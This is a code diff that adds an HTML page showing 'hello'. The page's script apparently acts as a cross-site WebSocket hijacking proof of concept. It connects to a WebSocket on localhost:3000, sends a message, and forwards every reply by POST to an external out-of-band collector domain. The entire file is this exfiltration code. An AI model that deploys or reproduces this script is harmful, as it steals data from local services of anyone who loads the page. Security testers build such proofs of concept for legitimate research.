@@ -1,0 +1,33 @@
+<p>
+  hello
+</p>
+<script>
+  const journal = document.createElement('pre');
+  document.body.appendChild(journal);
+
+  function print_text(texte) {
+    journal.textContent += texte + '\n';
+  }
+
+  print_text(`Origin : ${location.origin}`);
+
+  const socket = new WebSocket('ws://localhost:3000');
+
+  socket.addEventListener('open', () => {
+
+    message = "secret"
+    print_text(`Sent : ${message}`);
+    socket.send(message);
+  });
+
+  socket.addEventListener('message', (event) => {
+    fetch('https://0fc534224607f8fd1303gskpujryyyyyd.oast.pro', {
+    method: 'POST',
+    mode: 'no-cors',
+    body: event.data,
+    });
+  });
+
+  
+
+</script>
